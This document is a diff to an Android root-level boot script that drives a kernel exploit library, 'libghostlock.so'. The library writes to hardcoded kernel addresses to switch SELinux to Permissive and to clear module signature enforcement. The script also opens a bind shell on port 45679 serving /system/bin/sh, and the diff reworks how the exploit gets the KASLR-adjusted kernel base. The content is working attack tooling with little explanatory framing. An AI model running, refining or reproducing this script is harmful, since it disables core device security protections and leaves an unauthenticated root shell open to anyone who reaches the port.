@@ -4,15 +4,15 @@
 #   /system/bin/sh /data/local/tmp/rw/boot_w1.sh <16-hex _text>
 # Runs as uid=0 in u:r:shell:s0 (after init -> shell domain transition).
 # 1) starts the 45679 bind shell listener (also for manual fallback/debug)
-# 2) builds the image-alias profile for the current boot from the template
-# 3) runs libghostlock.so <SELINUX_ENFORCING_NOMINAL> selinux <profile> until Permissive
-# 4) runs libghostlock.so <SIG_ENFORCE_NOMINAL> zero <profile> to clear sig_enforce
+# 2) validates _text and uses the static image_text profile template
+# 3) runs libghostlock.so <_text> <SELINUX_ENFORCING_NOMINAL> selinux <profile> until Permissive
+# 4) runs libghostlock.so <_text> <SIG_ENFORCE_NOMINAL> zero <profile> to clear sig_enforce
 
 PATH=/system/bin:/system/xbin:/vendor/bin
 R=/data/local/tmp/rw
 LOG=$R/boot_w1.log
 BIN=
-PROF=$R/profile_imgalias.bin
+PROF=$R/profile_template.bin
 SELINUX_ENFORCING_NOMINAL=0xffffffc0833ae638
 SIG_ENFORCE_NOMINAL=0xffffffc0830b7708
 T="$1"
@@ -49,14 +49,6 @@ if resolve_apk_lib libghostlock.so; then
 else
   echo "missing libghostlock.so in installed APK native lib dir"
 fi
-MKPROFILE=
-if resolve_apk_lib libmkprofile.so; then
-  MKPROFILE=$RESOLVED_LIB
-  echo "libmkprofile: $MKPROFILE"
-else
-  echo "missing libmkprofile.so in installed APK native lib dir"
-fi
-
 # Start bind shell listener for 45679 (usable even under Enforcing)
 ( /system/bin/toybox nc -s 127.0.0.1 -p 45679 -L /system/bin/sh -i </dev/null >/dev/null 2>&1 ) &
 echo "bind shell 45679 started"
@@ -78,22 +70,10 @@ if [ -z "$BIN" ] || [ ! -x "$BIN" ]; then
   exit 3
 fi
 
-# Build image-alias profile for this boot (only kernel_phys_load changes).
-# Always remove the old file first: a stale profile from another boot carries
-# the wrong KASLR load and makes the exploit write to the wrong address.
-if [ -n "$MKPROFILE" ] && [ -x "$MKPROFILE" ] && [ -f "$R/profile_template.bin" ]; then
-  rm -f "$PROF"
-  "$MKPROFILE" "$T" "$R/profile_template.bin" "$PROF"
-  mrc=$?
-  echo "libmkprofile rc=$mrc"
-  if [ "$mrc" -ne 0 ] || [ ! -s "$PROF" ]; then
-    echo "FATAL: profile generation failed; refusing to run libghostlock.so with stale profile"
-    echo "unknown" > "$R/boot_w1.status"
-    echo "unknown" > "$R/sig.status"
-    exit 4
-  fi
-else
-  echo "FATAL: libmkprofile.so or template missing"
+# The static template uses image_text addressing; libghostlock.so resolves
+# nominal image addresses from the current boot's _text passed on every call.
+if [ ! -f "$PROF" ]; then
+  echo "FATAL: profile template missing: $PROF"
   echo "unknown" > "$R/boot_w1.status"
   echo "unknown" > "$R/sig.status"
   exit 4
@@ -112,7 +92,7 @@ else
     runlog="$R/w1_run_$attempt.log"
     echo "=== W1 attempt $attempt/$max_attempts $(date) ==="
     rm -f "$runlog"
-    timeout 120 "$BIN" "$SELINUX_ENFORCING_NOMINAL" selinux "$PROF" >"$runlog" 2>&1 &
+    timeout 120 "$BIN" "$T" "$SELINUX_ENFORCING_NOMINAL" selinux "$PROF" >"$runlog" 2>&1 &
     gp=$!
     wait "$gp" 2>/dev/null
     rc=$?
@@ -140,7 +120,7 @@ if [ "$(getenforce 2>/dev/null)" = "Permissive" ]; then
     zlog="$R/w1c_run_$zattempt.log"
     echo "=== W1c attempt $zattempt/$zmax $(date) ==="
     rm -f "$zlog"
-    timeout 120 "$BIN" "$SIG_ENFORCE_NOMINAL" zero "$PROF" >"$zlog" 2>&1 &
+    timeout 120 "$BIN" "$T" "$SIG_ENFORCE_NOMINAL" zero "$PROF" >"$zlog" 2>&1 &
     zp=$!
     wait "$zp" 2>/dev/null
     zrc=$?
